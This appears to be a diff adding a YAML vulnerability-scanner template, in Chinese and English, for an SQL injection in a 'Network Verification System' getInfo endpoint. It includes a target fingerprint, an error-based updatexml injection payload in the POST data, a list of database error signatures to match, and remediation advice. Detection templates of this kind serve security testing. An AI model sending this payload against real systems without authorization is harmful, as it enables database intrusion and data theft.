@@ -1,0 +1,94 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0376
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /index.php/api/Software/getInfo
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: data=123456&id=1 and updatexml(1,concat(0x7e,md5(123),0x7e),1)
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 网络验证系统getInfo参数存在SQL注入漏洞
+    Description: |-
+      ```
+      body="zhuya/js/base.js"
+      ```
+
+      ![image](https://github.com/wy876/POC/assets/139549762/fc89004e-3d6d-43b5-9d00-628468cb3d7a)
+      注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+      应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+    Solution: 使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+    AffectedProducts: 指纹：body="zhuya/js/base.js"
+  en:
+    Name: Network Verification System getInfo Parameter SQL Injection
+    Description: |-
+      ```
+      body="zhuya/js/base.js"
+      ```
+
+      ![image](https://github.com/wy876/POC/assets/139549762/fc89004e-3d6d-43b5-9d00-628468cb3d7a)
+      The injected payload causes the database to report an error; it is judged when the response body shows a database error signature — the error indicates that the injected content reached the SQL syntax layer and the application does not suppress errors.
+      No match when the application uses a uniform error page or has detailed error output disabled (boolean-based or time-based blind injection templates should be used instead); the error signature list can be extended or trimmed according to the target database dialect.
+    Solution: Use parameterized queries/prepared statements; disable detailed database error output and return a uniform error page in production.
+    AffectedProducts: 'Fingerprint: body="zhuya/js/base.js"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
